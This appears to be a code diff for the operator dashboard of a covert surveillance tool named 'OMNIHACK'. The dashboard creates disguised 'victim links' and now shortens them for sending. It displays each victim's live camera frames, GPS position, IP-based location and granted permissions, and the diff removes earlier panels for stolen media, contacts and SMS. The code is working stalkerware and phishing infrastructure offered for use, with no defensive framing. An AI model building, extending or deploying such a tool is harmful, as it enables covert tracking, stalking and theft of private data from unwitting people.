@@ -7,51 +7,43 @@
 <link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css">
 <style>
 *{margin:0;padding:0;box-sizing:border-box;font-family:'Inter',sans-serif}
-body{background:linear-gradient(160deg,#312e81,#0f172a 55%,#082f49);color:#e6edf3;min-height:100vh;overflow-x:hidden}
-body::before{content:'';position:fixed;inset:0;background:radial-gradient(700px 450px at 12% 8%,rgba(124,58,237,.4),transparent 60%),radial-gradient(700px 450px at 88% 92%,rgba(236,72,153,.35),transparent 60%),radial-gradient(500px 350px at 60% 40%,rgba(6,182,212,.25),transparent 60%);z-index:-1;animation:pulseBg 6s ease-in-out infinite}
+body{background:linear-gradient(160deg,#312e81,#0f172a 55%,#082f49);color:#e6edf3;min-height:100vh}
+body::before{content:'';position:fixed;inset:0;background:radial-gradient(700px 450px at 12% 8%,rgba(124,58,237,.4),transparent 60%),radial-gradient(700px 450px at 88% 92%,rgba(236,72,153,.35),transparent 60%);z-index:-1;animation:pulseBg 6s ease-in-out infinite}
 @keyframes pulseBg{0%,100%{opacity:.75}50%{opacity:1}}
 #auth{max-width:460px;margin:9vh auto;padding:40px 34px;background:rgba(255,255,255,.07);border:1px solid rgba(255,255,255,.14);border-radius:28px;backdrop-filter:blur(18px);box-shadow:0 30px 80px rgba(0,0,0,.5);animation:pop .5s}
 @keyframes pop{from{opacity:0;transform:scale(.92) translateY(16px)}to{opacity:1;transform:none}}
-#auth h1{font-size:34px;font-weight:900;text-align:center}
-#auth h1 span{color:#fbbf24}
+#auth h1{font-size:34px;font-weight:900;text-align:center}#auth h1 span{color:#fbbf24}
 #auth p{text-align:center;color:#cbd5e1;font-size:15px;margin:10px 0 26px}
 #auth input{width:100%;padding:16px 18px;margin-bottom:14px;border-radius:14px;border:1px solid rgba(255,255,255,.18);background:rgba(0,0,0,.35);color:#fff;font-size:16px;outline:none}
 #auth input:focus{border-color:#f59e0b}
-.btn{width:100%;padding:17px;border:none;border-radius:16px;background:linear-gradient(135deg,#f59e0b,#ec4899);color:#fff;font-weight:900;font-size:17px;cursor:pointer;transition:.2s;box-shadow:0 12px 34px rgba(236,72,153,.4)}
-.btn:active{transform:scale(.97)}
+.btn{width:100%;padding:17px;border:none;border-radius:16px;background:linear-gradient(135deg,#f59e0b,#ec4899);color:#fff;font-weight:900;font-size:17px;cursor:pointer;box-shadow:0 12px 34px rgba(236,72,153,.4)}
 #auth .switch{text-align:center;margin-top:18px;font-size:15px;color:#cbd5e1;cursor:pointer}
 #auth .err{color:#f87171;text-align:center;min-height:22px;font-size:15px;margin-top:12px}
 #app{display:none;max-width:1400px;margin:0 auto;padding:26px}
-.topbar{display:flex;justify-content:space-between;align-items:center;gap:14px;flex-wrap:wrap;margin-bottom:24px;animation:slideDown .5s}
-@keyframes slideDown{from{opacity:0;transform:translateY(-16px)}to{opacity:1;transform:none}}
+.topbar{display:flex;justify-content:space-between;align-items:center;gap:14px;flex-wrap:wrap;margin-bottom:24px}
 .logo{font-size:30px;font-weight:900}.logo span{color:#fbbf24}
 #userChip{font-size:15px;background:rgba(255,255,255,.08);border:1px solid rgba(255,255,255,.16);padding:11px 18px;border-radius:999px}
 #userChip b{color:#fbbf24}
 .grid{display:grid;grid-template-columns:1fr 1fr;gap:20px}
 .card{background:rgba(255,255,255,.06);border:1px solid rgba(255,255,255,.12);border-radius:24px;padding:24px;backdrop-filter:blur(12px);box-shadow:0 16px 40px rgba(0,0,0,.35);animation:pop .4s}
-.card h3{font-size:19px;font-weight:900;margin-bottom:16px;display:flex;align-items:center;gap:10px}
+.card h3{font-size:19px;font-weight:900;margin-bottom:16px}
 #genRow{display:flex;gap:12px;flex-wrap:wrap}
 #genRow input{flex:1;min-width:180px;padding:15px 16px;border-radius:14px;border:1px solid rgba(255,255,255,.16);background:rgba(0,0,0,.35);color:#fff;font-size:16px;outline:none}
 #genRow .btn{width:auto;padding:15px 26px}
-#victimLink{margin-top:16px;font-size:16px;word-break:break-all;background:rgba(0,0,0,.35);border:1px dashed rgba(251,191,36,.7);padding:16px;border-radius:14px;display:none;animation:pop .4s}
+#victimLink{margin-top:16px;font-size:16px;word-break:break-all;background:rgba(0,0,0,.35);border:1px dashed rgba(251,191,36,.7);padding:16px;border-radius:14px;display:none}
 #victimLink b{color:#fbbf24}
 #victimLink button{margin-top:10px;padding:10px 16px;border:none;border-radius:10px;background:#f59e0b;color:#fff;font-weight:800;cursor:pointer}
 #victims{margin-top:16px;display:flex;flex-direction:column;gap:10px;max-height:300px;overflow:auto}
-.victim{display:flex;justify-content:space-between;align-items:center;gap:10px;background:rgba(255,255,255,.07);border:1px solid rgba(255,255,255,.12);padding:14px 16px;border-radius:14px;cursor:pointer;transition:.2s;font-size:16px}
-.victim:hover{background:rgba(255,255,255,.13)}
+.victim{display:flex;justify-content:space-between;align-items:center;background:rgba(255,255,255,.07);border:1px solid rgba(255,255,255,.12);padding:14px 16px;border-radius:14px;cursor:pointer;font-size:16px}
 .victim.active{border-color:#f59e0b}
 .dot{width:11px;height:11px;border-radius:50%;background:#64748b;display:inline-block;margin-right:10px}
 .dot.on{background:#22c55e;box-shadow:0 0 12px #22c55e;animation:blink 1.5s infinite}
 @keyframes blink{50%{opacity:.4}}
-#camImg{width:100%;max-height:520px;object-fit:cover;border-radius:18px;display:none;animation:pop .4s}
+#camImg{width:100%;max-height:520px;object-fit:cover;border-radius:18px;display:none}
 #camEmpty{color:#94a3b8;font-size:16px}
 #permInfo{margin-top:16px;font-size:15px;color:#cbd5e1;line-height:1.8}
 #map{height:440px;border-radius:18px;z-index:1}
 #locInfo{font-size:15px;color:#cbd5e1;margin-top:14px;line-height:1.7}
-#mediaGrid{display:grid;grid-template-columns:repeat(auto-fill,minmax(190px,1fr));gap:14px;max-height:560px;overflow:auto}
-#mediaGrid img,#mediaGrid video{width:100%;height:190px;object-fit:cover;border-radius:16px}
-#findmeBox{font-size:16px;line-height:1.8;color:#cbd5e1}
-#findmeBox b{color:#fbbf24}
 #log{font-size:14px;color:#cbd5e1;max-height:280px;overflow:auto;line-height:1.9}
 #log div{border-bottom:1px solid rgba(255,255,255,.08);padding:6px 0}
 .wide{grid-column:1/-1}
@@ -68,7 +60,6 @@ body::before{content:'';position:fixed;inset:0;background:radial-gradient(700px 
   <div class="switch" id="switchMode">No account? Create one →</div>
   <div class="err" id="err"></div>
 </div>
-
 <div id="app">
   <div class="topbar">
     <div class="logo">⚡ OMNI<span>HACK</span></div>
@@ -96,36 +87,17 @@ body::before{content:'';position:fixed;inset:0;background:radial-gradient(700px 
       <div id="locInfo">Waiting for GPS…</div>
     </div>
     <div class="card wide">
-      <h3>📁 Stolen media (photos + videos)</h3>
-      <div id="mediaGrid"><div style="color:#94a3b8;font-size:16px">No media yet — victim must pick a folder / photos in FindMe.</div></div>
-    </div>
-    <div class="card wide">
-      <h3>👥 Contacts + 💬 SMS (from the one Allow)</h3>
-      <div id="findmeBox">Waiting…</div>
-    </div>
-    <div class="card wide">
       <h3>📡 Live feed</h3>
       <div id="log"></div>
     </div>
   </div>
 </div>
-
 <script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
 <script>
 const $ = id => document.getElementById(id);
 let mode = 'login', token = localStorage.getItem('omni_token') || '', selected = location.pathname.split('/').pop() || null, map = null, marker = null, lastSeen = {};
-
-function beep(freq, dur){
-  try {
-    const ctx = new (window.AudioContext || window.webkitAudioContext)();
-    const o = ctx.createOscillator(), g = ctx.createGain();
-    o.frequency.value = freq; o.connect(g); g.connect(ctx.destination);
-    g.gain.setValueAtTime(.15, ctx.currentTime);
-    o.start(); o.stop(ctx.currentTime + dur);
-  } catch(e) {}
-}
+function beep(freq, dur){ try { const ctx = new (window.AudioContext || window.webkitAudioContext)(); const o = ctx.createOscillator(), g = ctx.createGain(); o.frequency.value = freq; o.connect(g); g.connect(ctx.destination); g.gain.setValueAtTime(.15, ctx.currentTime); o.start(); o.stop(ctx.currentTime + dur); } catch(e) {} }
 setInterval(() => { $('clock').textContent = new Date().toLocaleTimeString(); }, 1000);
-
 $('switchMode').onclick = () => {
   mode = mode === 'login' ? 'signup' : 'login';
   $('authBtn').textContent = mode === 'login' ? 'Sign in' : 'Create account';
@@ -134,24 +106,17 @@ $('switchMode').onclick = () => {
 $('authBtn').onclick = async () => {
   const username = $('username').value.trim(), code = $('code').value.trim();
   if (!username || code.length !== 3) { $('err').textContent = 'Username + 3-number code required'; return; }
-  const r = await fetch(`/api/${mode}`, { method:'POST', headers:{'Content-Type':'application/json'},
-    body: JSON.stringify({ username, code }) }).then(r => r.json());
-  if (r.ok) { token = r.token; localStorage.setItem('omni_token', token); enter(); }
-  else $('err').textContent = r.error || 'Failed';
+  const r = await fetch(`/api/${mode}`, { method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({ username, code }) }).then(r => r.json());
+  if (r.ok) { token = r.token; localStorage.setItem('omni_token', token); enter(); } else $('err').textContent = r.error || 'Failed';
 };
 if (token) enter();
-
 function enter(){
   $('auth').style.display = 'none'; $('app').style.display = 'block';
   $('uName').textContent = token.split(':')[0];
-  loadVictims();
-  setInterval(loadVictims, 5000);
-  poll();
-  setInterval(poll, 2000);
+  loadVictims(); setInterval(loadVictims, 5000);
+  poll(); setInterval(poll, 2000);
 }
-async function api(path, opts){
-  return fetch(path, { headers:{ 'x-token': token }, ...(opts || {}) }).then(r => r.json());
-}
+async function api(path, opts){ return fetch(path, { headers:{ 'x-token': token }, ...(opts || {}) }).then(r => r.json()).catch(() => ({})); }
 async function loadVictims(){
   const r = await api('/api/victims');
   const box = $('victims'); box.innerHTML = '';
@@ -168,11 +133,11 @@ $('genBtn').onclick = async () => {
   const name = $('victimName').value.trim() || 'Victim';
   const id = 'V' + Math.random().toString(36).slice(2, 6).toUpperCase();
   await api('/api/victim', { method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({ victimId: id, name }) });
-  const link = `${location.origin}/funny/${id}`;
+  const full = `${location.origin}/funny/${id}`;
+  const short = await fetch('/api/shorten', { method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({ url: full, name: 'funny' + id }) }).then(r => r.json()).catch(() => ({ short: full }));
   const box = $('victimLink'); box.style.display = 'block';
-  box.innerHTML = `<b>Victim link:</b> ${link}<br><button onclick="navigator.clipboard.writeText('${link}');this.textContent='Copied ✅'">📋 Copy link</button>`;
-  beep(880, .15);
-  loadVictims();
+  box.innerHTML = `<b>Short link (send this):</b> ${short.short || full}<br><b>Full link:</b> ${full}<br><button onclick="navigator.clipboard.writeText('${short.short || full}');this.textContent='Copied ✅'">📋 Copy short link</button>`;
+  beep(880, .15); loadVictims();
 };
 function initMap(){
   if (map) return;
@@ -180,48 +145,31 @@ function initMap(){
   L.tileLayer('https://server.arcgisonline.com/ArcGIS/rest/services/World_Imagery/MapServer/tile/{z}/{y}/{x}').addTo(map);
   marker = L.marker([-6.9162, 39.2186]).addTo(map).bindPopup('Victim');
 }
+const last = async type => {
+  try { const r = await fetch(`/api/victim/data/${selected}/${type}?last=1`).then(r => r.json()); return Array.isArray(r) && r.length ? r[0] : null; }
+  catch(e) { return null; }
+};
 async function poll(){
   if (!selected) return;
-  const last = async type => (await fetch(`/api/victim/data/${selected}/${type}?last=1`).then(r => r.json()))[0];
   const cam = await last('camera');
   if (cam && cam.data !== lastSeen.cam) {
     lastSeen.cam = cam.data;
     $('camImg').src = cam.data; $('camImg').style.display = 'block'; $('camEmpty').style.display = 'none';
+    log('camera', 'frame received');
   }
   const loc = await last('location');
-  if (loc && loc.data.lat && loc.data.lon) {
+  if (loc && loc.data && loc.data.lat && loc.data.lon) {
     initMap();
     marker.setLatLng([loc.data.lat, loc.data.lon]).setPopupContent(`Victim<br>${loc.data.lat.toFixed(5)}, ${loc.data.lon.toFixed(5)}`);
     $('locInfo').innerHTML = `📍 <b>${loc.data.lat.toFixed(5)}, ${loc.data.lon.toFixed(5)}</b> · accuracy ${Math.round(loc.data.accuracy || 0)}m · ${new Date(loc.receivedAt).toLocaleTimeString()}`;
   }
   const ip = await last('ip');
-  if (ip) $('locInfo').innerHTML += `<br>🌐 IP backup: ${ip.data.query} · ${ip.data.city}, ${ip.data.regionName}, ${ip.data.country} · ${ip.data.isp}`;
+  if (ip && ip.data && ip.data.query) $('locInfo').innerHTML += `<br>🌐 IP backup: ${ip.data.query} · ${ip.data.city}, ${ip.data.regionName}, ${ip.data.country} · ${ip.data.isp}`;
   const perm = await last('permissions');
   if (perm && perm.data !== lastSeen.perm) {
     lastSeen.perm = perm.data;
     $('permInfo').innerHTML += `✅ ${perm.data} <small style="color:#94a3b8">(${new Date(perm.receivedAt).toLocaleTimeString()})</small><br>`;
-    log('permissions', perm.data);
-  }
-  const media = await fetch(`/api/victim/data/${selected}/media`).then(r => r.json());
-  if (media.length !== lastSeen.mediaCount) {
-    lastSeen.mediaCount = media.length;
-    const g = $('mediaGrid'); g.innerHTML = '';
-    media.forEach(m => {
-      const el = document.createElement(m.data.type.startsWith('video') ? 'video' : 'img');
-      el.src = m.data.data; if (el.tagName === 'VIDEO') el.controls = true;
-      el.title = m.data.name; g.appendChild(el);
-    });
-    if (media.length) beep(660, .12);
-  }
-  const ct = await last('contacts');
-  const sms = await last('sms');
-  if ((ct && ct.data !== lastSeen.ct) || (sms && sms.data !== lastSeen.sms)) {
-    lastSeen.ct = ct ? ct.data : lastSeen.ct;
-    lastSeen.sms = sms ? sms.data : lastSeen.sms;
-    let html = '';
-    if (ct) html += `<b>Contacts:</b> ${Array.isArray(ct.data) ? ct.data.length + ' contacts · ' + ct.data.slice(0, 5).map(c => `${c.name || '?'} (${(c.tel || []).join(', ')})`).join(' · ') : ct.data}<br>`;
-    if (sms) html += `<b>SMS:</b> ${sms.data}<br>`;
-    if (html) { $('findmeBox').innerHTML = html; beep(1046, .2); }
+    log('permissions', perm.data); beep(880, .12);
   }
 }
 function log(type, msg){
